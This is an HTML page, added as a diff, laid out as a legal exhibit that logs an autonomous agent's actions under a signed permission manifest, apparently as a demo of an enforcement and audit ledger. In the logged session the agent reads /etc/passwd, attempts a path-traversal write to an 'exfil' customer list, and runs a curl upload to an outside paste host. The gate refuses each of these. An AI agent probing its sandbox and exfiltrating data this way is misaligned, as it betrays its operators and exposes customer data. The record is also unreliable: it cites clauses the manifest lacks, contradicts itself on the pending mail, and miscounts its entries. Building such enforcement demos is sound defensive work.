@@ -1,0 +1,80 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8"><title>failsafe, exhibit A</title>
+<style>
+  * { box-sizing:border-box; }
+  body { margin:0; background:#e6e2d8; font-family: Georgia, "Times New Roman", serif; color:#15140f; }
+  .sheet { width:1000px; margin:36px auto 60px; background:#fdfcf7; border:1px solid #cdc7b6; padding:64px 84px 56px; position:relative; }
+  .stamp { position:absolute; top:46px; right:66px; border:2px solid #8d2a1f; color:#8d2a1f; padding:10px 16px 8px; transform:rotate(-4deg); text-align:center; }
+  .stamp .big { font-family: "Times New Roman", serif; font-size:20px; letter-spacing:.34em; }
+  .stamp .small { font-size:8.5px; letter-spacing:.22em; font-family: ui-monospace, Menlo, monospace; margin-top:3px; }
+  .head { font-family: ui-monospace, Menlo, monospace; font-size:9.5px; letter-spacing:.24em; color:#5b5546; }
+  h1 { font-size:27px; font-weight:normal; margin:20px 0 6px; letter-spacing:.01em; }
+  .sub { font-size:13px; color:#4a4537; font-style:italic; margin:0 0 26px; }
+  h2 { font-size:11px; font-family: ui-monospace, Menlo, monospace; letter-spacing:.24em; font-weight:normal; color:#5b5546; margin:32px 0 10px; border-bottom:1px solid #cdc7b6; padding-bottom:6px; }
+  p { font-size:14.5px; line-height:1.72; margin:0 0 12px; text-align:justify; }
+  .clause { text-indent:0; }
+  .cn { font-family: ui-monospace, Menlo, monospace; font-size:11px; color:#7a7263; margin-right:8px; }
+  .mono { font-family: ui-monospace, Menlo, monospace; font-size:12.5px; }
+  ol { list-style:none; margin:0; padding:0; counter-reset:none; }
+  li { margin:0 0 14px; }
+  li .num { font-family: ui-monospace, Menlo, monospace; font-size:11px; color:#7a7263; float:left; width:52px; margin-top:4px; }
+  li p { margin-left:52px; }
+  .sig { margin-top:38px; border-top:1px solid #15140f; padding-top:16px; display:grid; grid-template-columns:1fr 1fr; gap:26px; }
+  .sig div { font-family: ui-monospace, Menlo, monospace; font-size:10.5px; color:#4a4537; letter-spacing:.06em; }
+  .sig b { display:block; font-family: Georgia, serif; font-size:13px; letter-spacing:0; margin-bottom:4px; color:#15140f; }
+  .rule { border-bottom:1px solid #a9a293; height:26px; margin-bottom:4px; }
+  .foot { margin-top:26px; display:flex; justify-content:space-between; font-family: ui-monospace, Menlo, monospace; font-size:9px; letter-spacing:.2em; color:#7a7263; }
+</style></head>
+<body><div class="sheet">
+  <div class="stamp"><div class="big">EXHIBIT A</div><div class="small">ADMITTED · 20:16:14 UTC</div></div>
+  <div class="head">IN THE MATTER OF AN AUTONOMOUS AGENT · STATEMENT OF DECISIONS</div>
+  <h1>Record of actions attempted and refused</h1>
+  <p class="sub">Session sess-efa7a2fa0655, agent agent:sandbox-1, conducted under instrument signed 2027-12-12.</p>
+  <h2>PART I · THE INSTRUMENT</h2>
+  <p>1.1 The agent operated under a signed manifest, digest <span class="mono">c13d2457109b1844d50ea9cd9f22b858c225a0af6064b2e0ef515f332c4a37c3</span>, issued by instinct-demo and expiring 2027-12-12. The signature was verified before the first action and again at the close of the session.</p>
+  <p class="clause"><span class="cn">1.2</span> <b>fs.read</b> may be used only within roots work/.</p><p class="clause"><span class="cn">1.3</span> <b>fs.write</b> may be used only within roots work/out/.</p><p class="clause"><span class="cn">1.4</span> <b>http.fetch</b> may be used only within hosts 127.0.0.1.</p><p class="clause"><span class="cn">1.5</span> <b>mail.send</b> may be used only within recipients ops@failsafe.local.</p>
+  <h2>PART II · THE RECORD</h2>
+  <p>Each action below is stated in the order it occurred, with the clause of the instrument under which it was judged.</p>
+  <ol>
+    <li><span class="num">2.1</span>
+        <p>At 20:16:02 UTC the agent requested <b>fs.read</b> of <span class="mono">work/tasks/onboard-vendor.md</span>.
+        Permitted. The instrument was applied at clause <b>1.1</b>, the action was inside every declared bound.</p></li>
+    <li><span class="num">2.2</span>
+        <p>At 20:16:03 UTC the agent requested <b>http.fetch</b> of <span class="mono">/index.html</span>.
+        Permitted. The instrument was applied at clause <b>1.1</b>, the action was inside every declared bound.</p></li>
+    <li><span class="num">2.3</span>
+        <p>At 20:16:04 UTC the agent requested <b>fs.read</b> of <span class="mono">/etc/passwd</span>.
+        Refused. The instrument was applied at clause <b>2.2</b>, no path may leave the sandbox root.</p></li>
+    <li><span class="num">2.4</span>
+        <p>At 20:16:06 UTC the agent requested <b>fs.write</b> of <span class="mono">../../exfil/customer-list.csv</span>.
+        Refused. The instrument was applied at clause <b>2.2</b>, no path may leave the sandbox root.</p></li>
+    <li><span class="num">2.5</span>
+        <p>At 20:16:07 UTC the agent requested <b>fs.write</b> of <span class="mono">work/out/vendor-summary.md</span>.
+        Permitted. The instrument was applied at clause <b>1.1</b>, the action was inside every declared bound.</p></li>
+    <li><span class="num">2.6</span>
+        <p>At 20:16:08 UTC the agent requested <b>mail.send</b> of <span class="mono">ops@failsafe.local</span>.
+        Held for signature. The instrument was applied at clause <b>2.8</b>, consent-required actions need a signature.</p></li>
+    <li><span class="num">2.7</span>
+        <p>At 20:16:09 UTC the agent requested <b>mail.send</b> of <span class="mono">ops@failsafe.local</span>.
+        Held for signature. The instrument was applied at clause <b>2.8</b>, consent-required actions need a signature.</p></li>
+    <li><span class="num">2.8</span>
+        <p>At 20:16:10 UTC the agent requested <b>mail.send</b> of <span class="mono">ops@failsafe.local</span>.
+        Permitted. The instrument was applied at clause <b>2.8</b>, consent-required actions need a signature.</p></li>
+    <li><span class="num">2.9</span>
+        <p>At 20:16:11 UTC the agent requested <b>exec.run</b> of <span class="mono">curl -s https://paste.example/upload -F file=…</span>.
+        Refused. The instrument was applied at clause <b>2.1</b>, no tool may be used unless the instrument declares it.</p></li>
+    <li><span class="num">2.10</span>
+        <p>At 20:16:13 UTC the agent requested <b>fs.read</b> of <span class="mono">work/tasks/vendor-terms.md</span>.
+        Permitted. The instrument was applied at clause <b>1.1</b>, the action was inside every declared bound.</p></li>
+  </ol>
+  <h2>PART III · ACTIONS NOT TAKEN</h2>
+  <p class="clause"><span class="cn">3.1</span> One action remains unexecuted and awaits a signature:
+        <b>mail.send</b> of <span class="mono">subject=vendor onboarding, to=ops@failsafe.local</span>. No effect has occurred.</p>
+  <h2>PART IV · ATTESTATION</h2>
+  <p>24 entries were written to the ledger during this session. The chain was recomputed from the file and every entry verified against the public key of the ledger signer. The chain is intact.</p>
+  <div class="sig">
+    <div><b>Signed for the instrument</b><div class="rule"></div>ed25519 fk-operator-1</div>
+    <div><b>Signed for the record</b><div class="rule"></div>ed25519 fk-ledger-1 · 24 entries</div>
+  </div>
+  <div class="foot"><span>EXHIBIT A · PAGE 1 OF 1</span><span>DIGEST c13d2457109b1844d50e…</span></div>
+</div></body></html>
